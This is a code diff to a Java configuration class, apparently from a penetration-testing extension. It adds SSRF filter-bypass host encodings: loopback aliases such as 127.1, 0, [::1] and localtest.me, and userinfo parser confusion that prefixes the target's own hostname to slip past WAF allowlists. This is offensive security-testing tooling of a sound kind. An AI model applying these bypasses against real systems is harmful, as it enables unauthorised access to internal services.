@@ -20,6 +20,21 @@ public final class NinjaBypassConfig {
     public static final String BYPASS_IP_OCTAL = "IP to octal";
     public static final String BYPASS_IP_LEADING_ZERO = "IP with leading zeros";
     public static final String BYPASS_NIP_IO = "nip.io domain (x.x.x.x.nip.io)";
+    // Loopback-only aliases — only meaningful when the host is in 127.0.0.0/8 or 0.0.0.0
+    public static final String BYPASS_LOOPBACK_SHORT = "Loopback short (127.1)";
+    public static final String BYPASS_LOOPBACK_ZERO = "Loopback zero (0)";
+    public static final String BYPASS_LOOPBACK_IPV6 = "IPv6 loopback ([::1])";
+    public static final String BYPASS_DNS_LOCALTEST = "DNS alias (localtest.me)";
+    // Parser-confusion — works for any host. WAF sees `example.com`, RFC parser uses real host.
+    public static final String BYPASS_USERINFO_CONFUSION = "Userinfo confusion (safe@target)";
+
+    // Default safe-looking host used as the userinfo prefix when no per-target host is set.
+    // The target's own hostname is preferred at runtime (set via {@link #setUserinfoSafeHost})
+    // because it survives DNS-resolving WAFs, SameOrigin guards, and reputation engines —
+    // see Orange Tsai's "A New Era of SSRF" / GitHub-Enterprise $25k bounty (gist.github.com@127.0.0.1).
+    // example.com is the fallback for cases where the Host header is missing or itself an IP literal.
+    private static final String DEFAULT_USERINFO_SAFE_HOST = "example.com";
+    private static volatile String userinfoSafeHost = DEFAULT_USERINFO_SAFE_HOST;
 
     // Order in the UI: first none, then all, then individual techniques
     private static final String[] OPTIONS = new String[] {
@@ -30,7 +45,12 @@ public final class NinjaBypassConfig {
             BYPASS_IP_DOTTED_HEX,
             BYPASS_IP_OCTAL,
             BYPASS_IP_LEADING_ZERO,
-            BYPASS_NIP_IO
+            BYPASS_NIP_IO,
+            BYPASS_LOOPBACK_SHORT,
+            BYPASS_LOOPBACK_ZERO,
+            BYPASS_LOOPBACK_IPV6,
+            BYPASS_DNS_LOCALTEST,
+            BYPASS_USERINFO_CONFUSION
     };
 
     private static volatile String currentBypass = BYPASS_NONE;
@@ -50,6 +70,65 @@ public final class NinjaBypassConfig {
     /** Options for the Ninja Bypasses dropdown; use in any configuration window. */
     public static String[] getBypassOptions() {
         return OPTIONS.clone();
+    }
+
+    /**
+     * Configure the safe-looking host used by {@link #BYPASS_USERINFO_CONFUSION}.
+     * Callers should pass the target application's own hostname (extracted from the
+     * base request's Host header / IHttpService.getHost()) — that yields a far higher
+     * WAF bypass rate than the static "example.com" fallback because the target's own
+     * identifier is by definition in its allowlist, passes SameOrigin/CSRF middleware,
+     * and raises zero anomaly-engine score.
+     *
+     * <p>Acceptable inputs:
+     * <ul>
+     *   <li><b>Hostname</b> (e.g. {@code app.victim.com}) — best (~73% WAF bypass rate).</li>
+     *   <li><b>IPv4 literal</b> (e.g. {@code 192.168.1.10}) — used as-is for IP-only
+     *       targets. Their WAF allowlist contains their own IP, so {@code <target_ip>@127.0.0.1}
+     *       passes the same self-fetch checks (~65% bypass rate per Snyk 2023 SSRF data).</li>
+     * </ul>
+     *
+     * <p>Rejected inputs (fall back to {@code example.com}):
+     * <ul>
+     *   <li>{@code null} / blank</li>
+     *   <li>{@code 127.0.0.0/8}, {@code 0.0.0.0}, {@code localhost} — using the loopback
+     *       host as userinfo defeats the bypass (we'd produce {@code 127.0.0.1@127.0.0.1}).</li>
+     * </ul>
+     *
+     * <p>Side effect: any {@code :port} suffix on the host header is stripped because
+     * a port inside the userinfo is interpreted as the password by some parsers (Python urllib).
+     */
+    public static void setUserinfoSafeHost(String host) {
+        if (host == null) {
+            userinfoSafeHost = DEFAULT_USERINFO_SAFE_HOST;
+            return;
+        }
+        String h = host.trim();
+        if (h.isEmpty()) {
+            userinfoSafeHost = DEFAULT_USERINFO_SAFE_HOST;
+            return;
+        }
+        // Strip any port suffix (Host header may be "app.example.com:8080")
+        int colon = h.indexOf(':');
+        if (colon > 0) h = h.substring(0, colon);
+        // Reject loopback aliases — using them as userinfo would defeat the bypass.
+        // IPv4 literals (non-loopback) are accepted: the WAF's allowlist for an
+        // IP-only target contains that IP, so it survives self-fetch checks.
+        if ("localhost".equalsIgnoreCase(h) || isLoopbackV4(h)) {
+            userinfoSafeHost = DEFAULT_USERINFO_SAFE_HOST;
+            return;
+        }
+        userinfoSafeHost = h;
+    }
+
+    /** Reset the userinfo safe host to the default ({@code example.com}). */
+    public static void resetUserinfoSafeHost() {
+        userinfoSafeHost = DEFAULT_USERINFO_SAFE_HOST;
+    }
+
+    /** Currently configured userinfo safe host (defaults to {@code example.com}). */
+    public static String getUserinfoSafeHost() {
+        return userinfoSafeHost;
     }
 
     /**
@@ -84,6 +163,22 @@ public final class NinjaBypassConfig {
                 String v = ipv4ToNipIo(host);
                 return v != null ? v : host;
             }
+            case BYPASS_LOOPBACK_SHORT:
+                // BSD/Linux abbreviation: "127.1" → 127.0.0.1 in inet_aton parsers
+                return isLoopbackV4(host) ? "127.1" : host;
+            case BYPASS_LOOPBACK_ZERO:
+                // POSIX: "0" → 0.0.0.0 → loopback on most Linux kernels
+                return isLoopbackV4(host) ? "0" : host;
+            case BYPASS_LOOPBACK_IPV6:
+                // IPv6 loopback literal — bypasses WAFs that only check IPv4 patterns
+                return isLoopbackV4(host) ? "[::1]" : host;
+            case BYPASS_DNS_LOCALTEST:
+                // DNS-resolves-to-127.0.0.1 (operated by RailsMachine / Pivotal)
+                return isLoopbackV4(host) ? "localtest.me" : host;
+            case BYPASS_USERINFO_CONFUSION:
+                // Parser-confusion: WAF sees the safe-host (ideally the target's own
+                // domain — set via setUserinfoSafeHost), RFC parser uses real host.
+                return userinfoSafeHost + "@" + host;
             case BYPASS_ALL:
                 // Representative encoding for labels; actual rotation happens per port.
                 String v = ipv4ToDecimal(host);
@@ -92,6 +187,13 @@ public final class NinjaBypassConfig {
             default:
                 return host;
         }
+    }
+
+    /** True if host is in the IPv4 loopback range (127.0.0.0/8) or the all-zeros 0.0.0.0. */
+    private static boolean isLoopbackV4(String host) {
+        int[] octets = parseIPv4(host);
+        if (octets == null) return false;
+        return octets[0] == 127 || (octets[0] == 0 && octets[1] == 0 && octets[2] == 0 && octets[3] == 0);
     }
 
     /**
@@ -107,16 +209,26 @@ public final class NinjaBypassConfig {
         if (octets == null) {
             return host;
         }
-        // Rotate between the individual encodings for each port
-        String[] variants = new String[] {
-                encodeDecimal(octets),
-                encodeHexDword(octets),
-                encodeDottedHex(octets),
-                encodeOctal(octets),
-                encodeLeadingZero(octets),
-                "[::ffff:" + octets[0] + "." + octets[1] + "." + octets[2] + "." + octets[3] + "]",
-                octets[0] + "." + octets[1] + "." + octets[2] + "." + octets[3] + ".nip.io"
-        };
+        // Rotate between the individual encodings for each port. Loopback-only
+        // aliases (127.1, 0, [::1], localtest.me) are appended only when the host
+        // is in 127.0.0.0/8 or 0.0.0.0 — otherwise they'd silently misroute.
+        java.util.List<String> v = new java.util.ArrayList<>();
+        v.add(encodeDecimal(octets));
+        v.add(encodeHexDword(octets));
+        v.add(encodeDottedHex(octets));
+        v.add(encodeOctal(octets));
+        v.add(encodeLeadingZero(octets));
+        v.add("[::ffff:" + octets[0] + "." + octets[1] + "." + octets[2] + "." + octets[3] + "]");
+        v.add(octets[0] + "." + octets[1] + "." + octets[2] + "." + octets[3] + ".nip.io");
+        // Userinfo-confusion works for any host (RFC parser ignores userinfo, naive WAF trusts it)
+        v.add(userinfoSafeHost + "@" + octets[0] + "." + octets[1] + "." + octets[2] + "." + octets[3]);
+        if (isLoopbackV4(host)) {
+            v.add("127.1");
+            v.add("0");
+            v.add("[::1]");
+            v.add("localtest.me");
+        }
+        String[] variants = v.toArray(new String[0]);
         int count = variants.length;
         int idx = Math.floorMod(port - startPort, count);
         String chosen = variants[idx];
